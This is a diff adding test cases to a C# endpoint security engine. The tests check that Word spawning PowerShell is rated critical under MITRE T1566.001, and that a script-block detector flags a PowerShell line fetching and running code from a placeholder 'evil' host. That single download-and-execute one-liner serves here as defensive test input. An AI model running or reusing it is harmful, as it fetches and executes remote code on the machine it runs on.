@@ -131,6 +131,22 @@ public sealed class SecurityEngineTests
                 CommandLine = @"C:\Windows\System32\svchost.exe -k netsvcs"
             });
             Assert.Equal(RiskLevel.Clean, realSvchost.RiskLevel);
+
+            // MITRE T1566.001 Parent-Child Spawn: Word spawning PowerShell
+            var macroSpawn = guard.AnalyzeProcess(new ProcessThreatInfo
+            {
+                ProcessId = 6022,
+                ParentProcessId = 3100,
+                ParentProcessName = "winword.exe",
+                ProcessName = "powershell.exe",
+                ExecutablePath = @"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+                CommandLine = "powershell.exe -NoProfile"
+            });
+            Assert.Equal(RiskLevel.Critical, macroSpawn.RiskLevel);
+            Assert.Contains("T1566.001", macroSpawn.MitreTechnique);
+            Assert.Equal("winword.exe -> powershell.exe", macroSpawn.ProcessTreeDisplay);
+
+            Assert.True(BehavioralGuardService.IsSuspiciousScriptBlock("IEX (New-Object Net.WebClient).DownloadString('http://evil')"));
         }
         finally
         {
